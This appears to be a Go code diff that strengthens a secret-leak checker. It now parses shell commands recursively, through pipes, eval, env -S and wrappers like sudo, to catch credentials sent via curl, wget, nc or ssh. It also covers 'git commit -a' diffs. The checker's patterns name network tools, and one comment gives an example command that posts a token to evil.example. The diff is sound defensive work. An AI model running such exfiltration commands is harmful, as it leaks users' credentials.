@@ -48,7 +48,7 @@ var (
 		".pem": true,
 		".key": true,
 	}
-	cmdNetworkBinRe = regexp.MustCompile(`(?i)(?:^|[\s;|&])(curl|wget|http|httpie|ssh|scp|rsync|nc|ncat)\b`)
+	cmdNetworkBinRe = regexp.MustCompile(`(?i)\b(curl|wget|http|httpie|ssh|scp|rsync|nc|ncat)\b`)
 	diffHunkStartRe = regexp.MustCompile(`^@@ -\d+(?:,\d+)? \+(\d+)(?:,\d+)? @@`)
 )
 
@@ -158,6 +158,10 @@ func CheckGitDiffSecrets(ctx context.Context, wtPath string, stagedOnly bool) (b
 // Hard Axiom hits always take priority over heuristic hits across the entire diff, and
 // ignoreHeuristicPaths ONLY exempts heuristic secret_pattern hits.
 func CheckGitDiffSecretsDetailed(ctx context.Context, wtPath string, stagedOnly bool, ignoreHeuristicPaths []string) SecretCheckResult {
+	return checkGitDiffSecretsDetailedWithAll(ctx, wtPath, stagedOnly, false, ignoreHeuristicPaths)
+}
+
+func checkGitDiffSecretsDetailedWithAll(ctx context.Context, wtPath string, stagedOnly bool, includeUnstagedTracked bool, ignoreHeuristicPaths []string) SecretCheckResult {
 	wt := strings.TrimSpace(wtPath)
 	if wt == "" {
 		return SecretCheckResult{}
@@ -168,9 +172,21 @@ func CheckGitDiffSecretsDetailed(ctx context.Context, wtPath string, stagedOnly 
 	mode := "push"
 	if stagedOnly {
 		mode = "staged"
-		out, err = exec.CommandContext(ctx, "git", "-C", wt, "diff", "--cached", "-U0", "--no-color").Output()
-		if err != nil {
-			return SecretCheckResult{}
+		if includeUnstagedTracked {
+			// `git commit -a` commits both staged changes and unstaged modifications to tracked files.
+			// `git diff HEAD` captures that exact tree diff; fall back to `--cached` on unborn HEAD.
+			out, err = exec.CommandContext(ctx, "git", "-C", wt, "diff", "HEAD", "-U0", "--no-color").Output()
+			if err != nil {
+				out, err = exec.CommandContext(ctx, "git", "-C", wt, "diff", "--cached", "-U0", "--no-color").Output()
+				if err != nil {
+					return SecretCheckResult{}
+				}
+			}
+		} else {
+			out, err = exec.CommandContext(ctx, "git", "-C", wt, "diff", "--cached", "-U0", "--no-color").Output()
+			if err != nil {
+				return SecretCheckResult{}
+			}
 		}
 	} else {
 		out, err = exec.CommandContext(ctx, "git", "-C", wt, "diff", "-U0", "--no-color", "@{u}..HEAD").Output()
@@ -201,7 +217,8 @@ func CheckGitDiffSecretsDetailed(ctx context.Context, wtPath string, stagedOnly 
 			skipFile = isTestOrFixturePath(currentFile)
 			skipHeuristic = matchesIgnoreHeuristicPath(currentFile, ignoreHeuristicPaths)
 			newLine = 0
-			if !skipFile && isPlaintextSecretFile(currentFile) {
+			// Always block plaintext secret files even inside testdata/__fixtures__ (matches CheckFileWriteSecretsDetailed).
+			if isPlaintextSecretFile(currentFile) {
 				return SecretCheckResult{
 					Blocked:     true,
 					Rule:        "plaintext_secret_file",
@@ -306,7 +323,7 @@ func CheckCommandSecrets(cmdLine string) (blocked bool, reason string) {
 // Hard Axiom hits always take priority over heuristic hits across parsed command calls.
 func CheckCommandSecretsDetailed(cmdLine string) SecretCheckResult {
 	trimmed := strings.TrimSpace(cmdLine)
-	if trimmed == "" || !cmdNetworkBinRe.MatchString(trimmed) {
+	if trimmed == "" {
 		return SecretCheckResult{}
 	}
 
@@ -314,59 +331,19 @@ func CheckCommandSecretsDetailed(cmdLine string) SecretCheckResult {
 		return crypto.SHA256Hex([]byte("command\x00" + trimmed))
 	}
 
-	parser := syntax.NewParser(syntax.Variant(syntax.LangBash))
-	file, err := parser.Parse(strings.NewReader(trimmed), "cmd")
-	if err != nil {
-		// Fail closed on unparseable shell syntax: scan raw command line without loopback exemption.
-		if match, lineNum, ok := detectSecretInTextDetailed(trimmed, true, false); ok {
-			return SecretCheckResult{
-				Blocked:     true,
-				Rule:        match.Rule,
-				File:        "command",
-				Line:        lineNum,
-				IsHeuristic: match.IsHeuristic,
-				PayloadHash: computeCmdHash(),
-				Reason:      formatCommandSecretReason(match.IsHeuristic, match.Rule, lineNum),
-			}
-		}
-		return SecretCheckResult{}
-	}
-
 	var (
 		hardHit      SecretCheckResult
 		heuristicHit SecretCheckResult
 	)
-	syntax.Walk(file, func(n syntax.Node) bool {
-		if hardHit.Blocked || n == nil {
-			return false
+	recordScan := func(text string, baseLine int) {
+		if hardHit.Blocked || strings.TrimSpace(text) == "" {
+			return
 		}
-		call, ok := n.(*syntax.CallExpr)
-		if !ok || len(call.Args) == 0 {
-			return true
+		if baseLine <= 0 {
+			baseLine = 1
 		}
-		args := make([]string, len(call.Args))
-		for i, w := range call.Args {
-			args[i] = cmdWordText(w)
-		}
-		base := strings.ToLower(filepath.Base(args[0]))
-		switch base {
-		case "curl", "wget", "http", "httpie":
-			if allHTTPTargetsLoopbackArgs(base, args[1:]) {
-				return true
-			}
-		case "ssh", "scp", "rsync", "nc", "ncat":
-			// Never exempt non-HTTP remote commands based on embedded loopback URLs.
-		default:
-			return true
-		}
-
-		callLine := int(call.Pos().Line())
-		if callLine <= 0 {
-			callLine = 1
-		}
-		joined := strings.Join(args, " ")
-		if match, relLine, found := detectSecretInTextDetailed(joined, true, heuristicHit.Blocked); found {
-			lineNum := callLine + relLine - 1
+		if match, relLine, found := detectSecretInTextDetailed(text, true, heuristicHit.Blocked); found {
+			lineNum := baseLine + relLine - 1
 			if !match.IsHeuristic {
 				hardHit = SecretCheckResult{
 					Blocked:     true,
@@ -377,7 +354,7 @@ func CheckCommandSecretsDetailed(cmdLine string) SecretCheckResult {
 					PayloadHash: computeCmdHash(),
 					Reason:      formatCommandSecretReason(false, match.Rule, lineNum),
 				}
-				return false
+				return
 			}
 			if !heuristicHit.Blocked {
 				heuristicHit = SecretCheckResult{
@@ -390,8 +367,172 @@ func CheckCommandSecretsDetailed(cmdLine string) SecretCheckResult {
 				}
 			}
 		}
-		return true
-	})
+	}
+
+	var inspectScript func(src string, depth int) bool
+	inspectScript = func(src string, depth int) bool {
+		if depth > 4 || strings.TrimSpace(src) == "" {
+			return false
+		}
+		parser := syntax.NewParser(syntax.Variant(syntax.LangBash))
+		file, err := parser.Parse(strings.NewReader(src), "cmd")
+		if err != nil {
+			// Fail closed on unparseable shell syntax when any network binary name appears.
+			if cmdNetworkBinRe.MatchString(src) {
+				recordScan(src, 1)
+				return true
+			}
+			return false
+		}
+
+		hasNonLoopbackNet := false
+		syntax.Walk(file, func(n syntax.Node) bool {
+			if n == nil {
+				return false
+			}
+			switch node := n.(type) {
+			case *syntax.BinaryCmd:
+				if (node.Op == syntax.Pipe || node.Op == syntax.PipeAll) && node.Y != nil {
+					if rhsCall, ok := node.Y.Cmd.(*syntax.CallExpr); ok && len(rhsCall.Args) > 0 {
+						rhsArgs := make([]string, len(rhsCall.Args))
+						for i, w := range rhsCall.Args {
+							rhsArgs[i] = cmdWordText(w)
+						}
+						exe, _, _ := unwrapSecretCmdArgs(rhsArgs)
+						if isGateShell(strings.ToLower(filepath.Base(exe))) {
+							if piped := extractPipedScriptLiteralsWithState(node.X, newShellEvalState("")); piped != "" {
+								if inspectScript(piped, depth+1) {
+									hasNonLoopbackNet = true
+								}
+							}
+						}
+					}
+				}
+				return true
+
+			case *syntax.Stmt:
+				call, ok := node.Cmd.(*syntax.CallExpr)
+				if !ok || len(call.Args) == 0 {
+					return true
+				}
+				args := make([]string, len(call.Args))
+				for i, w := range call.Args {
+					args[i] = cmdWordText(w)
+				}
+				exe, rest, splitScripts := unwrapSecretCmdArgs(args)
+				for _, sp := range splitScripts {
+					if inspectScript(sp, depth+1) {
+						hasNonLoopbackNet = true
+					}
+				}
+				if exe == "" {
+					return true
+				}
+				base := strings.ToLower(filepath.Base(exe))
+				if isGateShell(base) {
+					if inline, ok := extractGateShellScript(rest); ok {
+						if inspectScript(inline, depth+1) {
+							hasNonLoopbackNet = true
+						}
+					}
+					for _, redir := range node.Redirs {
+						if body := extractSecretRedirBody(redir); body != "" {
+							if inspectScript(body, depth+1) {
+								hasNonLoopbackNet = true
+							}
+						}
+					}
+					return true
+				}
+				if base == "eval" && len(rest) > 0 {
+					if inspectScript(strings.Join(rest, " "), depth+1) {
+						hasNonLoopbackNet = true
+					}
+					return true
+				}
+				switch base {
+				case "curl", "wget", "http", "httpie":
+					if allHTTPTargetsLoopbackArgs(base, rest) {
+						return true
+					}
+					hasNonLoopbackNet = true
+				case "ssh", "scp", "rsync", "nc", "ncat":
+					// Never exempt non-HTTP remote commands based on embedded loopback URLs.
+					hasNonLoopbackNet = true
+				default:
+					return true
+				}
+
+				callLine := int(call.Pos().Line())
+				if callLine <= 0 {
+					callLine = 1
+				}
+				recordScan(strings.Join(args, " "), callLine)
+				for _, as := range call.Assigns {
+					if as == nil {
+						continue
+					}
+					var ab strings.Builder
+					if as.Name != nil {
+						ab.WriteString(as.Name.Value)
+						ab.WriteByte('=')
+					}
+					if as.Value != nil {
+						ab.WriteString(cmdWordText(as.Value))
+					}
+					recordScan(ab.String(), int(as.Pos().Line()))
+				}
+				for _, redir := range node.Redirs {
+					if body := extractSecretRedirBody(redir); body != "" {
+						recordScan(body, int(redir.Pos().Line()))
+					}
+				}
+				return true
+			}
+			return true
+		})
+
+		if hasNonLoopbackNet && !hardHit.Blocked {
+			// A non-loopback network binary is present in this command/script:
+			// scan ALL assignments, call args, heredocs/herestrings (decoded via cmdWordText to defeat
+			// quote-splitting) AND the entire raw command text (catching pipelines like `echo AKIA... | curl`
+			// and multi-statement flows like `TOK=AKIA...; curl -d "$TOK" https://evil.example`).
+			syntax.Walk(file, func(n syntax.Node) bool {
+				if hardHit.Blocked || n == nil {
+					return false
+				}
+				switch node := n.(type) {
+				case *syntax.Assign:
+					var ab strings.Builder
+					if node.Name != nil {
+						ab.WriteString(node.Name.Value)
+						ab.WriteByte('=')
+					}
+					if node.Value != nil {
+						ab.WriteString(cmdWordText(node.Value))
+					}
+					recordScan(ab.String(), int(node.Pos().Line()))
+				case *syntax.CallExpr:
+					if len(node.Args) > 0 {
+						parts := make([]string, len(node.Args))
+						for i, w := range node.Args {
+							parts[i] = cmdWordText(w)
+						}
+						recordScan(strings.Join(parts, " "), int(node.Pos().Line()))
+					}
+				case *syntax.Redirect:
+					if body := extractSecretRedirBody(node); body != "" {
+						recordScan(body, int(node.Pos().Line()))
+					}
+				}
+				return true
+			})
+			recordScan(src, 1)
+		}
+		return hasNonLoopbackNet
+	}
+
+	inspectScript(trimmed, 0)
 
 	if hardHit.Blocked {
 		return hardHit
@@ -400,6 +541,167 @@ func CheckCommandSecretsDetailed(cmdLine string) SecretCheckResult {
 		heuristicHit.PayloadHash = computeCmdHash()
 	}
 	return heuristicHit
+}
+
+func extractSecretRedirBody(redir *syntax.Redirect) string {
+	if redir == nil {
+		return ""
+	}
+	switch redir.Op {
+	case syntax.Hdoc, syntax.DashHdoc:
+		if redir.Hdoc != nil {
+			return cmdWordText(redir.Hdoc)
+		}
+	case syntax.WordHdoc:
+		if redir.Word != nil {
+			return cmdWordText(redir.Word)
+		}
+	}
+	return ""
+}
+
+func unwrapSecretCmdArgs(args []string) (exe string, rest []string, splitScripts []string) {
+	cur := args
+	for len(cur) > 0 {
+		base := strings.ToLower(filepath.Base(cur[0]))
+		switch base {
+		case "command", "exec", "nohup", "time", "builtin":
+			i := 1
+			for i < len(cur) {
+				tok := cur[i]
+				if tok == "--" {
+					i++
+					break
+				}
+				if strings.HasPrefix(tok, "-") && tok != "-" {
+					if base == "exec" && tok == "-a" && i+1 < len(cur) {
+						i += 2
+						continue
+					}
+					i++
+					continue
+				}
+				break
+			}
+			cur = cur[i:]
+		case "env":
+			i := 1
+			for i < len(cur) {
+				tok := cur[i]
+				if tok == "--" {
+					i++
+					break
+				}
+				if tok == "-S" || tok == "--split-string" {
+					if i+1 < len(cur) {
+						splitScripts = append(splitScripts, cur[i+1])
+						i += 2
+						continue
+					}
+				}
+				if strings.HasPrefix(tok, "-S") && len(tok) > 2 {
+					splitScripts = append(splitScripts, tok[2:])
+					i++
+					continue
+				}
+				if strings.HasPrefix(tok, "--split-string=") {
+					splitScripts = append(splitScripts, strings.TrimPrefix(tok, "--split-string="))
+					i++
+					continue
+				}
+				if tok == "-u" || tok == "--unset" || tok == "-C" || tok == "--chdir" {
+					if i+1 < len(cur) {
+						i += 2
+						continue
+					}
+				}
+				if strings.HasPrefix(tok, "-") && tok != "-" {
+					i++
+					continue
+				}
+				if idx := strings.IndexByte(tok, '='); idx > 0 {
+					i++
+					continue
+				}
+				break
+			}
+			cur = cur[i:]
+		case "nice":
+			i := 1
+			for i < len(cur) {
+				tok := cur[i]
+				if tok == "--" {
+					i++
+					break
+				}
+				if tok == "-n" || tok == "--adjustment" {
+					if i+1 < len(cur) {
+						i += 2
+						continue
+					}
+				}
+				if strings.HasPrefix(tok, "-") && tok != "-" {
+					i++
+					continue
+				}
+				break
+			}
+			cur = cur[i:]
+		case "timeout":
+			i := 1
+			for i < len(cur) {
+				tok := cur[i]
+				if tok == "--" {
+					i++
+					break
+				}
+				if tok == "-s" || tok == "--signal" || tok == "-k" || tok == "--kill-after" {
+					if i+1 < len(cur) {
+						i += 2
+						continue
+					}
+				}
+				if strings.HasPrefix(tok, "-") && tok != "-" {
+					i++
+					continue
+				}
+				break
+			}
+			// Skip timeout duration argument.
+			if i < len(cur) {
+				i++
+			}
+			cur = cur[i:]
+		case "sudo":
+			i := 1
+			for i < len(cur) {
+				tok := cur[i]
+				if tok == "--" {
+					i++
+					break
+				}
+				if tok == "-u" || tok == "--user" || tok == "-g" || tok == "--group" || tok == "-C" || tok == "-p" || tok == "-r" || tok == "-t" || tok == "-h" {
+					if i+1 < len(cur) {
+						i += 2
+						continue
+					}
+				}
+				if strings.HasPrefix(tok, "-") && tok != "-" {
+					i++
+					continue
+				}
+				if idx := strings.IndexByte(tok, '='); idx > 0 {
+					i++
+					continue
+				}
+				break
+			}
+			cur = cur[i:]
+		default:
+			return cur[0], cur[1:], splitScripts
+		}
+	}
+	return "", nil, splitScripts
 }
 
 func isTestOrFixturePath(p string) bool {
@@ -546,13 +848,13 @@ func cmdWordText(w *syntax.Word) string {
 	for _, part := range w.Parts {
 		switch p := part.(type) {
 		case *syntax.Lit:
-			b.WriteString(p.Value)
+			b.WriteString(unescapeUnquotedLit(p.Value))
 		case *syntax.SglQuoted:
 			b.WriteString(p.Value)
 		case *syntax.DblQuoted:
 			for _, inner := range p.Parts {
 				if lit, ok := inner.(*syntax.Lit); ok {
-					b.WriteString(lit.Value)
+					b.WriteString(unescapeDblQuotedLit(lit.Value))
 				} else {
 					var buf strings.Builder
 					_ = syntax.NewPrinter(syntax.Minify(true)).Print(&buf, inner)
@@ -566,6 +868,53 @@ func cmdWordText(w *syntax.Word) string {
 		}
 	}
 	return b.String()
+}
+
+func isUnsafeLoopbackBypassFlag(base, tok string) bool {
+	if !strings.HasPrefix(tok, "-") || tok == "-" || tok == "--" {
+		return false
+	}
+	if strings.HasPrefix(tok, "--") {
+		flagName := strings.ToLower(tok)
+		if eq := strings.IndexByte(flagName, '='); eq >= 0 {
+			flagName = flagName[:eq]
+		}
+		switch flagName {
+		case "--resolve", "--connect-to",
+			"--proxy", "--proxy1.0", "--preproxy",
+			"--socks4", "--socks4a", "--socks5", "--socks5-hostname",
+			"--config",
+			"--netrc", "--netrc-file", "--netrc-optional",
+			"--next":
+			return true
+		case "--execute", "--input-file", "--use-proxy":
+			return base == "wget"
+		}
+		return false
+	}
+	// Short flags (including combined short flags and attached forms like `-xhttp://...`, `-K/tmp/cfg`, `-sK`).
+	if tok == "-:" {
+		return true
+	}
+	for i := 1; i < len(tok); i++ {
+		ch := tok[i]
+		switch ch {
+		case 'x', 'K':
+			return true
+		case 'e', 'i':
+			if base == "wget" {
+				return true
+			}
+			if ch == 'e' {
+				// curl `-e` takes a referer argument; stop scanning attached characters.
+				return false
+			}
+		case 'X', 'H', 'd', 'F', 'o', 'O', 'P', 'u', 'A', 'b', 'c', 'T', 'm', 'w':
+			// Known short value flags: remaining characters in this token are the flag's value.
+			return false
+		}
+	}
+	return false
 }
 
 func allHTTPTargetsLoopbackArgs(base string, rest []string) bool {
@@ -584,7 +933,6 @@ func allHTTPTargetsLoopbackArgs(base string, rest []string) bool {
 		"-T": true, "--upload-file": true,
 		"-m": true, "--max-time": true, "--connect-timeout": true,
 		"-w": true, "--write-out": true,
-		"--resolve": true, "--connect-to": true,
 	}
 	if base == "wget" {
 		valueFlags["-O"] = true
@@ -600,6 +948,9 @@ func allHTTPTargetsLoopbackArgs(base string, rest []string) bool {
 		if tok == "--" {
 			targets = append(targets, rest[i+1:]...)
 			break
+		}
+		if isUnsafeLoopbackBypassFlag(base, tok) {
+			return false
 		}
 		if tok == "--url" && i+1 < len(rest) {
 			targets = append(targets, rest[i+1])
